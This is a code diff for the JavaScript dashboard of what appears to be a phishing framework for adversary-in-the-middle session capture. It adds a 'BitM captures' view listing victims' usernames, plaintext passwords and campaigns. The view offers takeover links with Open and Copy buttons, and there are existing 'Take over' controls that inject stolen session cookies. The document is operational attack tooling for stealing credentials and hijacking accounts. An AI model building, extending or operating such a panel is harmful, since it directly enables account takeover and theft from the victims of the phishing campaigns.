@@ -70,7 +70,7 @@ var API = {
 };
 
 var S = {
-  sessions: [], total: 0, stats: null,
+  sessions: [], links: [], total: 0, stats: null, view: 'sessions',
   q: { search: '', phishlet: '', tokens: '', stage: '', sort: 'create_time', dir: 'desc' },
   pageNum: 0, pageSize: 25,
   selected: {}, timer: null, ext: false, cur: null
@@ -86,6 +86,7 @@ var ICO = {
   menu: '<path d="M4 7h16M4 12h16M4 17h16"/>',
   shield: '<path d="M12 3l7 3v5.2c0 4.3-2.9 8.1-7 9.3-4.1-1.2-7-5-7-9.3V6z"/>',
   key: '<circle cx="8" cy="15" r="3.5"/><path d="M10.6 12.4 20 3M17 6l3 3M14 9l2.5 2.5"/>',
+  link: '<path d="M10 13a5 5 0 0 0 7.1 0l2-2a5 5 0 0 0-7.1-7.1l-1.1 1.1"/><path d="M14 11a5 5 0 0 0-7.1 0l-2 2A5 5 0 0 0 12 20.1l1.1-1.1"/>',
   globe: '<circle cx="12" cy="12" r="8.5"/><path d="M3.5 12h17M12 3.5c2.4 2.4 3.7 5.4 3.7 8.5s-1.3 6.1-3.7 8.5c-2.4-2.4-3.7-5.4-3.7-8.5S9.6 5.9 12 3.5z"/>',
   activity: '<path d="M3 12h4l2.5-6 4 12L16 12h5"/>'
 };
@@ -104,21 +105,31 @@ function renderChrome() {
     '</div>' +
     '<nav class="nav">' +
       '<div class="nav-group">Monitor</div>' +
-      '<div class="nav-item active">' + ico('sessions') + '<span>Sessions</span><span class="count">' + stats.total_sessions + '</span></div>' +
+      '<div class="nav-item' + (S.view === 'sessions' ? ' active' : '') + '" data-act="view" data-id="sessions">' + ico('sessions') + '<span>Sessions</span><span class="count">' + stats.total_sessions + '</span></div>' +
+      '<div class="nav-item' + (S.view === 'bitm' ? ' active' : '') + '" data-act="view" data-id="bitm">' + ico('link') + '<span>BitM captures</span><span class="count" id="bitmCount">' + (S.links ? S.links.length : 0) + '</span></div>' +
     '</nav>' +
     '<div class="side-foot">' +
       '<span><span class="dot" id="liveDot"></span> live</span>' +
       '<span class="dim" style="font-family:var(--mono);font-size:10px">' + rate + '% hit</span>' +
     '</div>';
 
-  $('#pageTitle').textContent = 'Sessions';
-  $('#pageDesc').textContent = stats.with_tokens + ' with tokens · ' + stats.unique_ips + ' unique IPs · ' + stats.active_sessions + ' active now';
-  $('#topActions').innerHTML =
-    '<button class="btn sm" data-act="theme" title="Toggle light/dark">' + ico('theme') + '</button>' +
-    '<button class="btn sm" data-act="export" data-id="csv">' + ico('csv') + ' CSV</button>' +
-    '<button class="btn sm" data-act="export" data-id="json">JSON</button>' +
-    '<button class="btn sm" data-act="refresh">' + ico('refresh') + ' Refresh</button>' +
-    '<button class="btn sm" data-act="logout">' + ico('logout') + ' Logout</button>';
+  if (S.view === 'bitm') {
+    $('#pageTitle').textContent = 'BitM captures';
+    $('#pageDesc').textContent = (S.links ? S.links.length : 0) + ' saved capture links · kept separately from cookie history';
+    $('#topActions').innerHTML =
+      '<button class="btn sm" data-act="theme" title="Toggle light/dark">' + ico('theme') + '</button>' +
+      '<button class="btn sm" data-act="refresh">' + ico('refresh') + ' Refresh</button>' +
+      '<button class="btn sm" data-act="logout">' + ico('logout') + ' Logout</button>';
+  } else {
+    $('#pageTitle').textContent = 'Sessions';
+    $('#pageDesc').textContent = stats.with_tokens + ' with tokens · ' + stats.unique_ips + ' unique IPs · ' + stats.active_sessions + ' active now';
+    $('#topActions').innerHTML =
+      '<button class="btn sm" data-act="theme" title="Toggle light/dark">' + ico('theme') + '</button>' +
+      '<button class="btn sm" data-act="export" data-id="csv">' + ico('csv') + ' CSV</button>' +
+      '<button class="btn sm" data-act="export" data-id="json">JSON</button>' +
+      '<button class="btn sm" data-act="refresh">' + ico('refresh') + ' Refresh</button>' +
+      '<button class="btn sm" data-act="logout">' + ico('logout') + ' Logout</button>';
+  }
 }
 
 /* ---------------- compact stats ---------------- */
@@ -152,6 +163,7 @@ async function render() {
     }
     try { S.stats = await API.get('/api/v1/overview'); } catch (e) {}
     renderChrome();
+    if (S.view === 'bitm') { await renderBitmLinksView(); return; }
     var q = 'limit=' + S.pageSize + '&offset=' + (S.pageNum * S.pageSize) +
       '&search=' + encodeURIComponent(S.q.search) + '&phishlet=' + encodeURIComponent(S.q.phishlet) +
       '&stage=' + encodeURIComponent(S.q.stage) + '&sort=' + S.q.sort + '&dir=' + S.q.dir;
@@ -201,6 +213,57 @@ async function render() {
   } catch (e) {
     $('#content').innerHTML = '<div class="empty"><div class="big">⚠</div>' + esc(e.message || e) + '</div>';
   }
+}
+function bitmStatusBadge(l) {
+  var st = l.status || '';
+  if (l.live) return '<span class="badge ok">live browser</span>';
+  if (st === 'verified') return '<span class="badge ok">verified</span>';
+  if (st === 'needs_review') return '<span class="badge warn">review</span>';
+  if (st === 'pending') return '<span class="badge mut">pending</span>';
+  if (st === 'saved') return '<span class="badge acc">saved</span>';
+  if (st === 'profile_missing') return '<span class="badge err">profile missing</span>';
+  return '<span class="badge mut">' + esc(st || 'archived') + '</span>';
+}
+async function renderBitmLinksView() {
+  var d = await API.get('/api/v1/bitm-links');
+  S.links = d.links || [];
+  var bc = document.getElementById('bitmCount'); if (bc) bc.textContent = S.links.length;
+  var pd = document.getElementById('pageDesc'); if (pd) pd.textContent = S.links.length + ' saved capture links · kept separately from cookie history';
+  var h = '';
+  if (!S.links.length) {
+    h = '<div class="card"><div class="empty"><div class="big">◇</div>No saved BitM capture links yet.<div class="hint mt8">BitM links appear here as soon as a BitM session starts. Clearing session history keeps these links and their browser profiles.</div></div></div>';
+  } else {
+    h = '<div class="card pad0"><table><thead><tr><th>User</th><th>Provider / type</th><th>Status</th><th>Capture link</th><th>Updated</th><th></th></tr></thead><tbody>';
+    S.links.forEach(function (l) {
+      var userCell = l.username ? esc(l.username) : (l.lead_email ? esc(l.lead_email) : '<span class="dim">unknown user</span>');
+      if (l.label) userCell = '<span class="badge mut" style="margin-right:6px">' + esc(l.label) + '</span>' + userCell;
+      if (l.password) userCell += '<div class="mono dim" style="font-size:11px;margin-top:2px">' + esc(l.password) + '</div>';
+      if (l.campaign) userCell += '<div class="dim" style="font-size:11px;margin-top:2px">campaign: ' + esc(l.campaign) + '</div>';
+      var prov = '<span class="badge acc">' + esc(l.kind === 'dynamic' ? 'dynamic' : (l.phishlet || 'bitm')) + '</span>';
+      if (l.provider_host) prov += '<div class="dim mono" style="font-size:11px;margin-top:3px">' + esc(l.provider_host) + '</div>';
+      var linkCell = l.takeover_url ? '<span class="copy mono trunc" style="display:inline-block;max-width:320px;vertical-align:middle" data-act="copy" data-copy="' + esc(l.takeover_url) + '" title="' + esc(l.takeover_url) + '">' + esc(l.takeover_url) + '</span>' : '<span class="dim">no link</span>';
+      var actions = '';
+      if (l.takeover_url) {
+        actions += '<button class="btn xs primary" data-act="open-target" data-copy="' + esc(l.takeover_url) + '">Open</button>' +
+                   '<button class="btn xs" data-act="copy" data-copy="' + esc(l.takeover_url) + '">Copy</button>';
+      }
+      actions += '<button class="btn xs" data-act="bitm-rename" data-id="' + esc(l.token) + '">Label</button>' +
+                 '<button class="btn xs danger" data-act="bitm-del" data-id="' + esc(l.token) + '">Delete</button>';
+      h += '<tr>' +
+        '<td>' + userCell + '</td>' +
+        '<td>' + prov + '</td>' +
+        '<td>' + bitmStatusBadge(l) + '</td>' +
+        '<td>' + linkCell + '</td>' +
+        '<td class="dim" title="' + esc(fmtTime(l.updated_at)) + '">' + ago(l.updated_at) + '</td>' +
+        '<td class="right actions">' + actions + '</td>' +
+        '</tr>';
+    });
+    h += '</tbody></table></div>';
+  }
+  $('#content').innerHTML =
+    '<div class="card mb14" style="padding:14px 16px"><div class="hint" style="line-height:1.55">Saved BitM capture links are kept separately from session history and cookies. Clearing sessions in <b>Sessions</b> keeps these links and their saved browser profiles. Deleting a saved link closes its browser and removes its profile from this server.</div>' +
+    (S.links.length ? '<div class="actions mt10"><button class="btn sm danger" data-act="bitm-clear">Delete all saved links</button></div>' : '') +
+    '</div>' + h;
 }
 function stageBadge(s) {
   var st = s.stage === undefined ? 0 : s.stage;
@@ -253,6 +316,7 @@ async function openSession(id) {
       row('Username', s.username || '-', s.username) + row('Password', s.password || '-', s.password) +
       row('Status', (s.stage_name || 'visited') + (s.usable ? '' : ' (not confirmed)')) +      row('IP', s.remote_addr || '-') + row('Location', geo) +
       row('Captured', fmtTime(s.create_time)) + row('Landing URL', s.landing_url || '-') +
+      (s.custom && s.custom.bitm_takeover_url ? row('BitM link', s.custom.bitm_takeover_url, s.custom.bitm_takeover_url) : '') +
     '</div>' +
     (s.usable ? '' : '<div class="note warn mt8"><b>Not usable.</b> ' + esc(s.usable_reason || 'no cookie evidence') +
       (s.missing_cookies && s.missing_cookies.length ? '<div class="mt8 mono" style="font-size:11px">missing: ' + esc(s.missing_cookies.join(', ')) + '</div>' : '') +
@@ -260,6 +324,7 @@ async function openSession(id) {
     '<div class="field mt14"><label>User agent</label><div class="pre">' + esc(s.useragent || '-') + '</div></div>' +
     '<div class="field"><label>Cookies ' + (s.has_tokens ? '<span class="badge ' + (s.usable ? 'ok' : 'mut') + '">' + s.token_count + ' stored</span>' : '<span class="badge mut">none</span>') + '</label><div class="pre">' + esc(tok) + '</div></div>';
   openDrawer('Session #' + s.id + ' · ' + esc(s.phishlet), body,
+    (s.custom && s.custom.bitm_takeover_url ? '<button class="btn sm primary" data-act="open-target" data-copy="' + esc(s.custom.bitm_takeover_url) + '">Open BitM</button>' : '') +
     (s.has_tokens && s.stage >= 2 ? '<button class="btn sm ' + (s.usable ? 'primary' : '') + '" data-act="inject" data-id="' + s.id + '">Take over</button>' : '') +
     '<button class="btn sm" data-act="sess-export" data-id="' + s.id + '">Cookies JSON</button>' +
     '<button class="btn sm danger" data-act="sess-del" data-id="' + s.id + '">Delete</button>');
@@ -373,6 +438,34 @@ var ACTIONS = {
   logout: function () { run(async function () { await API.post('/api/v1/logout'); location.href = '/login'; }); },
   copy: function (id, el) { copy(el.getAttribute('data-copy')); },
   pg: function (id) { S.pageNum += (id === 'next' ? 1 : -1); render(); },
+  view: function (id) { S.view = id === 'bitm' ? 'bitm' : 'sessions'; closeDrawer(); render(); },
+  'bitm-open': function (id, el) { window.open(el.getAttribute('data-copy'), '_blank'); },
+  'bitm-del': function (id) {
+    if (!confirm('Delete this saved BitM capture link and its browser profile?\n\nThis does not affect other links or session history.')) return;
+    run(async function () {
+      await API.del('/api/v1/bitm-links/' + encodeURIComponent(id));
+      toast('Capture link deleted', 'ok');
+      render();
+    });
+  },
+  'bitm-clear': function () {
+    if (!confirm('Delete ALL saved BitM capture links and their browser profiles?\n\nSession history is not affected.')) return;
+    run(async function () {
+      var r = await API.post('/api/v1/bitm-links/clear', {});
+      toast('Deleted ' + (r.deleted || 0) + ' saved link(s)', 'ok');
+      render();
+    });
+  },
+  'bitm-rename': function (id) {
+    var cur = (S.links || []).filter(function (l) { return l.token === id; })[0];
+    var label = prompt('Label for this capture link (for example the recipient email or note):', cur ? (cur.label || '') : '');
+    if (label === null) return;
+    run(async function () {
+      await API.post('/api/v1/bitm-links/' + encodeURIComponent(id) + '/label', { label: label });
+      toast('Label saved', 'ok');
+      render();
+    });
+  },
   export: function (id) { window.open(scopeURL('/api/v1/sessions/export?format=' + id)); },
   sess: function (id) { run(function () { return openSession(id); }); },
   'sess-del': function (id) { if (confirm('Delete session #' + id + '?')) run(async function () { await API.del('/api/v1/sessions/' + id); toast('Deleted', 'ok'); closeDrawer(); render(); }); },
